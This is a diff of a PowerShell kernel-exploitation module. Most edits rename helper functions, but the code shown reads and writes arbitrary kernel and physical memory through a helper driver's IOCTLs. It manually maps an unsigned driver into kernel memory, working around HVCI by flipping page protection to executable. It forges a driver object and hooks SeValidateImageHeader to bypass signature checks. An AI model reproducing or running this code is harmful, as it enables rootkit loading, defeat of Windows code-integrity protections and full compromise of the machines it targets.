-        $status = Invoke-IoctlCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x22202C -InOutPtr $inOutPtr -InputSize 16 -OutputSize 0
+        $status = Invoke-DriveCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x22202C -InOutPtr $inOutPtr -InputSize 16 -OutputSize 0
         [PSCustomObject]@{
             MsrIndex  = $MsrIndex
             CoreIndex = $CoreIndex
@@ -892,7 +1997,7 @@ function Write-CpuMsr {
         }
     }
     finally {
-        Free-IntPtr $inOutPtr -Method Auto
+        Release-IntPtr $inOutPtr -Method Auto
     }
 }
 #endregion
@@ -907,9 +2012,9 @@ function Map-PhysicalMemoryView {
     )
     Assert-KernelHandle $Handle
 
-    $inOutPtr = New-IntPtr -Size 24 -TypeSize ([Int64], [Int64], [Int64]) -Values ($PhysicalAddress, $Size, 0)
+    $inOutPtr = Set-IntPtr -Size 24 -TypeSize ([Int64], [Int64], [Int64]) -Values ($PhysicalAddress, $Size, 0)
     try {
-        $status    = Invoke-IoctlCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x22200C -InOutPtr $inOutPtr -InputSize 24 -OutputSize 24
+        $status    = Invoke-DriveCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x22200C -InOutPtr $inOutPtr -InputSize 24 -OutputSize 24
         $mappedPtr = [Marshal]::ReadIntPtr($inOutPtr, 16)
 
         [PSCustomObject]@{
@@ -920,7 +2025,7 @@ function Map-PhysicalMemoryView {
         }
     }
     finally {
-        Free-IntPtr $inOutPtr -Method Auto
+        Release-IntPtr $inOutPtr -Method Auto
     }
 }
 function Unmap-PhysicalMemoryView {
@@ -930,16 +2035,16 @@ function Unmap-PhysicalMemoryView {
     )
     Assert-KernelHandle $Handle
 
-    $unmapPtr = New-IntPtr -Size 8 -TypeSize ([Int64]) -Values ([Int64]$MappedUserAddress.ToInt64())
+    $unmapPtr = Set-IntPtr -Size 8 -TypeSize ([Int64]) -Values ([Int64]$MappedUserAddress.ToInt64())
     try {
-        $status = Invoke-IoctlCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222010 -InOutPtr $unmapPtr -InputSize 8 -OutputSize 0
+        $status = Invoke-DriveCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222010 -InOutPtr $unmapPtr -InputSize 8 -OutputSize 0
         [PSCustomObject]@{
             MappedUserAddress = $MappedUserAddress
             Status            = $status
         }
     }
     finally {
-        Free-IntPtr $unmapPtr -Method Auto
+        Release-IntPtr $unmapPtr -Method Auto
     }
 }
 
@@ -962,7 +2067,7 @@ function Map-IoSpaceView {
         'WriteCombined' { 2 }
     }
 
-    $inOutPtr = New-IntPtr -Size 48
+    $inOutPtr = Set-IntPtr -Size 48
     try {
         [Marshal]::WriteInt64($inOutPtr, 0,  $PhysicalAddress)
         [Marshal]::WriteInt64($inOutPtr, 8,  $Size)
@@ -972,7 +2077,7 @@ function Map-IoSpaceView {
         [Marshal]::WriteInt64($inOutPtr, 32, $PreviousSize)
         [Marshal]::WriteInt64($inOutPtr, 40, 0)
 
-        $status    = Invoke-IoctlCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222040 -InOutPtr $inOutPtr -InputSize 48 -OutputSize 48
+        $status    = Invoke-DriveCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222040 -InOutPtr $inOutPtr -InputSize 48 -OutputSize 48
         $mappedPtr = [Marshal]::ReadIntPtr($inOutPtr, 40)
 
         [PSCustomObject]@{
@@ -984,7 +2089,7 @@ function Map-IoSpaceView {
         }
     }
     finally {
-        Free-IntPtr $inOutPtr -Method Auto
+        Release-IntPtr $inOutPtr -Method Auto
     }
 }
 function Unmap-IoSpaceView {
@@ -995,16 +2100,16 @@ function Unmap-IoSpaceView {
     )
     Assert-KernelHandle $Handle
 
-    $inOutPtr = New-IntPtr -Size 16 -TypeSize ([Int64], [Int64]) -Values ([Int64]$MappedUserAddress.ToInt64(), $Size)
+    $inOutPtr = Set-IntPtr -Size 16 -TypeSize ([Int64], [Int64]) -Values ([Int64]$MappedUserAddress.ToInt64(), $Size)
     try {
-        $status = Invoke-IoctlCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222044 -InOutPtr $inOutPtr -InputSize 16 -OutputSize 0
+        $status = Invoke-DriveCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222044 -InOutPtr $inOutPtr -InputSize 16 -OutputSize 0
         [PSCustomObject]@{
             MappedUserAddress = $MappedUserAddress
             Status            = $status
         }
     }
     finally {
-        Free-IntPtr $inOutPtr -Method Auto
+        Release-IntPtr $inOutPtr -Method Auto
     }
 }
 
@@ -1022,14 +2127,14 @@ function New-KernelPoolAlloc {
     $tagBytes = [System.Text.Encoding]::ASCII.GetBytes($PoolTag.PadRight(4).Substring(0,4))
     $tagVal   = [BitConverter]::ToInt32($tagBytes, 0)
 
-    $inOutPtr = New-IntPtr -Size 24
+    $inOutPtr = Set-IntPtr -Size 24
     try {
         [Marshal]::WriteInt64($inOutPtr, 0, [Int64]$Size)         # Size (offset 0)
         [Marshal]::WriteInt32($inOutPtr, 8, [Int32]$tagVal)       # PoolTag (offset 8)
         # Reserved at offset 12 = 0
         # KernelAddress output at offset 16
 
-        $status = Invoke-IoctlCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222060 -InOutPtr $inOutPtr -InputSize 24 -OutputSize 24
+        $status = Invoke-DriveCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222060 -InOutPtr $inOutPtr -InputSize 24 -OutputSize 24
 
         $kernelAddr = [Marshal]::ReadInt64($inOutPtr, 16)
 
@@ -1041,7 +2146,7 @@ function New-KernelPoolAlloc {
         }
     }
     finally {
-        Free-IntPtr $inOutPtr -Method Auto
+        Release-IntPtr $inOutPtr -Method Auto
     }
 }
 function Free-KernelPoolAlloc {
@@ -1055,12 +2160,12 @@ function Free-KernelPoolAlloc {
     $tagBytes = [System.Text.Encoding]::ASCII.GetBytes($PoolTag.PadRight(4).Substring(0,4))
     $tagVal   = [BitConverter]::ToInt32($tagBytes, 0)
 
-    $inOutPtr = New-IntPtr -Size 16
+    $inOutPtr = Set-IntPtr -Size 16
     try {
         [Marshal]::WriteInt64($inOutPtr, 0, $KernelAddress)       # KernelAddress (offset 0)
         [Marshal]::WriteInt32($inOutPtr, 8, [Int32]$tagVal)       # PoolTag (offset 8)
 
-        $status = Invoke-IoctlCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222064 -InOutPtr $inOutPtr -InputSize 16 -OutputSize 0
+        $status = Invoke-DriveCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222064 -InOutPtr $inOutPtr -InputSize 16 -OutputSize 0
 
         [PSCustomObject]@{
             KernelAddress = $KernelAddress
@@ -1069,7 +2174,7 @@ function Free-KernelPoolAlloc {
         }
     }
     finally {
-        Free-IntPtr $inOutPtr -Method Auto
+        Release-IntPtr $inOutPtr -Method Auto
     }
 }
 #endregion
@@ -1085,16 +2190,16 @@ function Read-KernelVaToUserAlloc {
     )
     Assert-KernelHandle $Handle
 
-    $inOutPtr = New-IntPtr -Size 24 -TypeSize ([Int64], [Int64], [Int64]) -Values ($TargetVA, $Size, 0)
+    $inOutPtr = Set-IntPtr -Size 24 -TypeSize ([Int64], [Int64], [Int64]) -Values ($TargetVA, $Size, 0)
     try {
-        $status = Invoke-IoctlCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222004 -InOutPtr $inOutPtr -InputSize 24 -OutputSize 24
+        $status = Invoke-DriveCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222004 -InOutPtr $inOutPtr -InputSize 24 -OutputSize 24
         $allocPtr = [Marshal]::ReadIntPtr($inOutPtr, 16)
 
         if ($allocPtr -ne [IntPtr]::Zero -and $HexView) {
             Format-HexView -Address $allocPtr -Size $Size -Mode 16x
         }
         if ($allocPtr -ne [IntPtr]::Zero -and $AutoFree) {
-            Free-IntPtr $allocPtr -Method Auto
+            Release-IntPtr $allocPtr -Method Auto
             $allocPtr = [IntPtr]::Zero
         }
 
@@ -1106,7 +2211,7 @@ function Read-KernelVaToUserAlloc {
         }
     }
     finally {
-        Free-IntPtr $inOutPtr -Method Auto
+        Release-IntPtr $inOutPtr -Method Auto
     }
 }
 
@@ -1120,15 +2225,15 @@ function Write-KernelVaMemory {
     Assert-KernelHandle $Handle
     if ($Bytes.Length -eq 0) { throw "Bytes array cannot be empty." }
 
-    $srcBufPtr = New-IntPtr -Size $Bytes.Length
-    $inOutPtr  = New-IntPtr -Size 24 -TypeSize ([Int64], [Int64], [Int64]) -Values (
+    $srcBufPtr = Set-IntPtr -Size $Bytes.Length
+    $inOutPtr  = Set-IntPtr -Size 24 -TypeSize ([Int64], [Int64], [Int64]) -Values (
         $TargetVA,
         [Int64]$srcBufPtr.ToInt64(),
         [Int64]$Bytes.Length
     )
     try {
         [Marshal]::Copy($Bytes, 0, $srcBufPtr, $Bytes.Length)
-        $status = Invoke-IoctlCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222008 -InOutPtr $inOutPtr -InputSize 24 -OutputSize 0
+        $status = Invoke-DriveCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222008 -InOutPtr $inOutPtr -InputSize 24 -OutputSize 0
 
         [PSCustomObject]@{
             TargetVA     = $TargetVA
@@ -1137,8 +2242,8 @@ function Write-KernelVaMemory {
         }
     }
     finally {
-        Free-IntPtr $srcBufPtr -Method Auto
-        Free-IntPtr $inOutPtr -Method Auto
+        Release-IntPtr $srcBufPtr -Method Auto
+        Release-IntPtr $inOutPtr -Method Auto
     }
 }
 
@@ -1166,8 +2271,8 @@ function Read-PhysicalMemory {
         'WriteCombined' { 2 }
     }
 
-    $recvBuf  = New-IntPtr -Size $Size
-    $inOutPtr = New-IntPtr -Size 40
+    $recvBuf  = Set-IntPtr -Size $Size
+    $inOutPtr = Set-IntPtr -Size 40
     try {
         [Marshal]::WriteInt64($inOutPtr, 0,  $effectivePA)
         [Marshal]::WriteInt64($inOutPtr, 8,  [Int64]$recvBuf.ToInt64())
@@ -1176,7 +2281,7 @@ function Read-PhysicalMemory {
         [Marshal]::WriteInt32($inOutPtr, 28, $(if ($UseMmCopyMemory) { 1 } else { 0 }))
         [Marshal]::WriteInt64($inOutPtr, 32, 0)
 
-        $status    = Invoke-IoctlCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222048 -InOutPtr $inOutPtr -InputSize 40 -OutputSize 40
+        $status    = Invoke-DriveCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222048 -InOutPtr $inOutPtr -InputSize 40 -OutputSize 40
         $bytesRead = [Int64][Marshal]::ReadInt64($inOutPtr, 32)
         $copied    = @()
 
@@ -1199,8 +2304,8 @@ function Read-PhysicalMemory {
         }
     }
     finally {
-        Free-IntPtr $recvBuf -Method Auto
-        Free-IntPtr $inOutPtr -Method Auto
+        Release-IntPtr $recvBuf -Method Auto
+        Release-IntPtr $inOutPtr -Method Auto
     }
 }
 
@@ -1221,8 +2326,8 @@ function Write-PhysicalMemory {
         'WriteCombined' { 2 }
     }
 
-    $srcBuf   = New-IntPtr -Size $Bytes.Length
-    $inOutPtr = New-IntPtr -Size 40
+    $srcBuf   = Set-IntPtr -Size $Bytes.Length
+    $inOutPtr = Set-IntPtr -Size 40
     try {
         [Marshal]::Copy($Bytes, 0, $srcBuf, $Bytes.Length)
 
@@ -1233,7 +2338,7 @@ function Write-PhysicalMemory {
         [Marshal]::WriteInt32($inOutPtr, 28, 0)
         [Marshal]::WriteInt64($inOutPtr, 32, 0)
 
-        $status       = Invoke-IoctlCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x22204C -InOutPtr $inOutPtr -InputSize 40 -OutputSize 40
+        $status       = Invoke-DriveCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x22204C -InOutPtr $inOutPtr -InputSize 40 -OutputSize 40
         $bytesWritten = [Int64][Marshal]::ReadInt64($inOutPtr, 32)
 
         [PSCustomObject]@{
@@ -1244,8 +2349,8 @@ function Write-PhysicalMemory {
         }
     }
     finally {
-        Free-IntPtr $srcBuf -Method Auto
-        Free-IntPtr $inOutPtr -Method Auto
+        Release-IntPtr $srcBuf -Method Auto
+        Release-IntPtr $inOutPtr -Method Auto
     }
 }
 #endregion
@@ -1305,7 +2410,7 @@ function Read-KernelInt64([Int64]$VA) {
         if (-not $r.Status.Success -or $r.AllocatedUserPtr -eq [IntPtr]::Zero) { return 0L }
         return [Int64][Marshal]::ReadInt64($r.AllocatedUserPtr, 0)
     } finally {
-        if ($r.AllocatedUserPtr -ne [IntPtr]::Zero) { Free-IntPtr $r.AllocatedUserPtr -Method NtHandle }
+        if ($r.AllocatedUserPtr -ne [IntPtr]::Zero) { Release-IntPtr $r.AllocatedUserPtr -Method NtHandle }
     }
 }
 function Read-KernelInt32([Int64]$VA) {
@@ -1314,7 +2419,7 @@ function Read-KernelInt32([Int64]$VA) {
         if (-not $r.Status.Success -or $r.AllocatedUserPtr -eq [IntPtr]::Zero) { return 0 }
         return [Int32][Marshal]::ReadInt32($r.AllocatedUserPtr, 0)
     } finally {
-        if ($r.AllocatedUserPtr -ne [IntPtr]::Zero) { Free-IntPtr $r.AllocatedUserPtr -Method NtHandle }
+        if ($r.AllocatedUserPtr -ne [IntPtr]::Zero) { Release-IntPtr $r.AllocatedUserPtr -Method NtHandle }
     }
 }
 
@@ -1330,7 +2435,7 @@ function Read-KernelInt32([Int64]$VA) {
         }
     }
 
-    $Marshal = [System.Runtime.InteropServices.Marshal]
+    $Marshal = [Marshal]
 
     # ================================================================
     #  Logging helper -- writes to screen AND appends to log file
@@ -1391,7 +2496,7 @@ function Read-KernelInt32([Int64]$VA) {
     }
 
     $RawBytes = [System.IO.File]::ReadAllBytes($DriverPath)
-    $Pin = [System.Runtime.InteropServices.GCHandle]::Alloc($RawBytes, 'Pinned')
+    $Pin = [GCHandle]::Alloc($RawBytes, 'Pinned')
     $RawBase = $Pin.AddrOfPinnedObject()
 
     # Track state for crash diagnostics
@@ -1492,7 +2597,7 @@ function Read-KernelInt32([Int64]$VA) {
             # Win11/HVCI: MmAllocateIndependentPages allocates from PFN database
             # Pages start WRITABLE. After image write, we flip to EXECUTABLE
             # via MmSetPageProtection (Phase 5.5). Both are unexported PDB resolve.
-            $AllocRVA = Resolve-SymbolFromPdb -FunctionName MmAllocateIndependentPages
+            $AllocRVA = Resolve-SymbolRva -FunctionName MmAllocateIndependentPages
             $AllocVA  = [Int64]($KernelBase + $AllocRVA)
             Log ("  MmAllocateIndependentPages at 0x{0:X}" -f $AllocVA)
 
@@ -1501,7 +2606,7 @@ function Read-KernelInt32([Int64]$VA) {
             Log ("  Used MmAllocateIndependentPages (PFN direct, writable)") 'OK'
         } else {
             # Win10: NonPagedPool (0) is already RWX, no HVCI
-            $AllocRVA = Resolve-SymbolFromFile -DllName ntoskrnl.exe -FunctionName ExAllocatePoolWithTag | select -ExpandProperty RVA
+            $AllocRVA = Resolve-ExportAddress -DllName ntoskrnl.exe -FunctionName ExAllocatePoolWithTag | select -ExpandProperty RVA
             $AllocVA  = [Int64]($KernelBase + $AllocRVA)
             $PoolBase = Invoke-KernelFunctionAtVa -Handle $handle -FunctionVA $AllocVA -Args @(0L, [Int64]$ImageSize, [Int64]0x4472764D) | select -ExpandProperty ReturnValue
         }
@@ -1646,7 +2751,7 @@ function Read-KernelInt32([Int64]$VA) {
                         # Resolve from PE export table locally (no SSDT call needed)
                         $Addr = 0
                         try {
-                            $SymResult = Resolve-SymbolFromFile `
+                            $SymResult = Resolve-ExportAddress `
                                 -DllName $Dll -FunctionName $FnName -ErrorAction SilentlyContinue
                             if ($SymResult -and $SymResult.RVA) {
                                 $Addr = [Int64]($KernelBase + [Int64]$SymResult.RVA)
@@ -1659,14 +2764,14 @@ function Read-KernelInt32([Int64]$VA) {
                         if ($Addr -eq 0) {
                             $UPtr = Init-NativeString -Value $FnName -Encoding Unicode
                             try {
-                                $AllocRVA = Resolve-SymbolFromFile -DllName ntoskrnl.exe -FunctionName MmGetSystemRoutineAddress | select -ExpandProperty RVA
+                                $AllocRVA = Resolve-ExportAddress -DllName ntoskrnl.exe -FunctionName MmGetSystemRoutineAddress | select -ExpandProperty RVA
                                 $AllocVA  = [Int64]($KernelBase + $AllocRVA)
                                 $Addr     = Invoke-KernelFunctionAtVa -Handle $handle -FunctionVA $AllocVA -Args @($UPtr, 0L) | select -ExpandProperty ReturnValue
                             } catch {
                                 Log ("    SSDT fallback failed for {0}!{1}: {2}" -f $Dll, $FnName, $_.Exception.Message) 'ERROR'
                                 $Addr = 0
                             } finally {
-                                Free-NativeString -StringPtr $UPtr
+                                Release-NativeString -StringPtr $UPtr
                             }
                         }
 
@@ -1732,7 +2837,7 @@ function Read-KernelInt32([Int64]$VA) {
             $State.Phase = 'PHASE5_5_SET_PROTECTION'
             Log "PHASE 5.5: MmSetPageProtection PAGE_EXECUTE_READWRITE..."
 
-            $ProtRVA = Resolve-SymbolFromPdb -FunctionName MmSetPageProtection
+            $ProtRVA = Resolve-SymbolRva -FunctionName MmSetPageProtection
             $ProtVA  = [Int64]($KernelBase + $ProtRVA)
             Log ("  MmSetPageProtection at 0x{0:X}" -f $ProtVA)
 
@@ -1756,7 +2861,7 @@ function Read-KernelInt32([Int64]$VA) {
 
         # 6a: IoDriverObjectType
         $State.Phase = 'PHASE6a_IoDriverObjectType'
-        $TypeRVA = [Int64](Resolve-SymbolFromFile `
+        $TypeRVA = [Int64](Resolve-ExportAddress `
             -DllName ntoskrnl.exe -FunctionName IoDriverObjectType |
             Select-Object -ExpandProperty RVA)
         $TypeVA  = [Int64]($KernelBase + $TypeRVA)
@@ -1767,15 +2872,15 @@ function Read-KernelInt32([Int64]$VA) {
         try {
             $TypePtr = [Int64][Marshal]::ReadInt64($readRes.AllocatedUserPtr, 0)
         } finally {
-            Free-IntPtr $readRes.AllocatedUserPtr -Method NtHandle
+            Release-IntPtr $readRes.AllocatedUserPtr -Method NtHandle
         }
         Log ("  IoDriverObjectType at 0x{0:X} -> 0x{1:X}" -f $TypeVA, $TypePtr)
 
         # 6b: ObCreateObject
         $State.Phase = 'PHASE6b_ObCreateObject'
         $NamePtr    = Init-NativeString -Value "\Driver\${DriverName}" -Encoding Unicode
-        $ObjAttrPtr = New-IntPtr -Size 48
-        $OutPtr     = New-IntPtr -Size 8
+        $ObjAttrPtr = Set-IntPtr -Size 48
+        $OutPtr     = Set-IntPtr -Size 8
 
         $Marshal::WriteInt32($ObjAttrPtr, 0,  48)
         $Marshal::WriteInt64($ObjAttrPtr, 8,  0)
@@ -1786,7 +2891,7 @@ function Read-KernelInt32([Int64]$VA) {
 
         Log ("  Calling ObCreateObject (TypeObj=0x{0:X}, Size=0x{1:X})..." -f $TypePtr, $DrvObjSize)
 
-        $AllocRVA = Resolve-SymbolFromFile -DllName ntoskrnl.exe -FunctionName ObCreateObject | select -ExpandProperty RVA
+        $AllocRVA = Resolve-ExportAddress -DllName ntoskrnl.exe -FunctionName ObCreateObject | select -ExpandProperty RVA
         $AllocVA  = [Int64]($KernelBase + $AllocRVA)
         $St = Invoke-KernelFunctionAtVa -Handle $handle -FunctionVA $AllocVA -Args @(
             0L, $TypePtr, $ObjAttrPtr.ToInt64(), 0L, 0L,
@@ -1806,7 +2911,7 @@ function Read-KernelInt32([Int64]$VA) {
         # 6c: Build + write DRIVER_OBJECT
         $State.Phase = 'PHASE6c_InitDriverObject'
 
-        $IopRVA = [Int64](Resolve-SymbolFromPdb -FunctionName IopInvalidDeviceRequest)
+        $IopRVA = [Int64](Resolve-SymbolRva -FunctionName IopInvalidDeviceRequest)
         $IopVA  = [Int64]($KernelBase + $IopRVA)
         Log ("  IopInvalidDeviceRequest = 0x{0:X}" -f $IopVA)
 
@@ -1840,13 +2945,13 @@ function Read-KernelInt32([Int64]$VA) {
         # 6d: ObInsertObject + ObMakeTemporaryObject
         $State.Phase = 'PHASE6d_ObInsert'
         Log "  ObInsertObject..."
-        $AllocRVA = Resolve-SymbolFromFile -DllName ntoskrnl.exe -FunctionName ObInsertObject | select -ExpandProperty RVA
+        $AllocRVA = Resolve-ExportAddress -DllName ntoskrnl.exe -FunctionName ObInsertObject | select -ExpandProperty RVA
         $AllocVA  = [Int64]($KernelBase + $AllocRVA)
         $St = Invoke-KernelFunctionAtVa -Handle $handle -FunctionVA $AllocVA `
             -Args @($DrvObjVA, 0L, [Int64]0x1F01FF, 0L, 0L, 0L) | select -ExpandProperty ReturnValue
 
         Log "  ObMakeTemporaryObject..."
-        $AllocRVA = Resolve-SymbolFromFile -DllName ntoskrnl.exe -FunctionName ObMakeTemporaryObject | select -ExpandProperty RVA
+        $AllocRVA = Resolve-ExportAddress -DllName ntoskrnl.exe -FunctionName ObMakeTemporaryObject | select -ExpandProperty RVA
         $AllocVA  = [Int64]($KernelBase + $AllocRVA)
         $St = Invoke-KernelFunctionAtVa -Handle $handle -FunctionVA $AllocVA `
             -Args @($DrvObjVA, 0L) | select -ExpandProperty ReturnValue
@@ -1917,13 +3022,13 @@ function Read-KernelInt32([Int64]$VA) {
             Log ("  Opening handle to {0}..." -f $filePath)
 
             $FileHandle       = [IntPtr]::Zero
-            $IoStatusBlock    = New-IntPtr -Size 16
-            $ObjectAttributes = New-IntPtr -Size 48 -WriteSizeAtZero
+            $IoStatusBlock    = Set-IntPtr -Size 16
+            $ObjectAttributes = Set-IntPtr -Size 48 -WriteSizeAtZero
             $ObjectName       = Init-NativeString -Encoding Unicode -Value $filePath
             $Marshal::WriteIntPtr($ObjectAttributes, 0x10, $ObjectName)
             $Marshal::WriteInt32($ObjectAttributes,  0x18, 0x40)
 
-            $hr = $NtApi::NtCreateFile(
+            $hr = $KHNtApi::NtCreateFile(
                 ([ref]$FileHandle),
                 0xC0000000,
                 $ObjectAttributes,
@@ -1937,16 +3042,15 @@ function Read-KernelInt32([Int64]$VA) {
                 0x00
             )
 
-            Free-IntPtr -handle $IoStatusBlock
-            Free-IntPtr -handle $ObjectAttributes
-            Free-NativeString -StringPtr $ObjectName
+            Release-IntPtr -handle $IoStatusBlock
+            Release-IntPtr -handle $ObjectAttributes
+            Release-NativeString -StringPtr $ObjectName
 
             if ($hr -eq 0) {
                 $DevHandle = $FileHandle
                 Log ("  Handle = 0x{0:X}" -f $DevHandle.ToInt64()) 'OK'
             } else {
-                $err = Parse-ErrorMessage -MessageId $hr -Flags NTSTATUS
-                Log ("  NtCreateFile failed: 0x{0:X8} {{{1}}}" -f $hr, $err) 'WARN'
+                Log ("  NtCreateFile failed: 0x{0:X8}" -f $hr) 'WARN'
             }
         }
 
@@ -1990,13 +3094,20 @@ Write-Host
 # Configuration & Handle Validation
 # ---------------------------------------------------------------------------
 
-# Case Windows 11, Disable HVCI
+if (-not (Test-Path Function:\Invoke-SeValidateImageHeaderHook)) {
+  Write-Error "Load PPLcontrol.ps1 for missing exports"
+  return
+}
+
+# Windows 11 Case, Must Disable HVCI
+# Invoke-Driver, export from PPLcontrol.ps1
 # Invoke-Driver -DriverPath 'D:\Working Project\KernelHelper.sys' -DeviceName KernelHelper
 # $hFile = Session get from printOut
 
-# Case Windows 10 .. 
+# Windows 10 Case, HVCI is off by design
+# SeValidateImageHeaderHook, export from PPLcontrol.ps1
 Invoke-SeValidateImageHeaderHook -Install
-$hFile = Get-FileHandle KernelHelper
+$hFile = Get-DriverHandle KernelHelper -LoadService
 Invoke-SeValidateImageHeaderHook -Remove
 
 Assert-KernelHandle -Handle $hFile
@@ -2006,5 +3117,5 @@ try {
   # Job here
 }
 finally {
-  Free-IntPtr $hFile -Method NtHandle
+  Release-IntPtr $hFile -Method NtHandle
 }
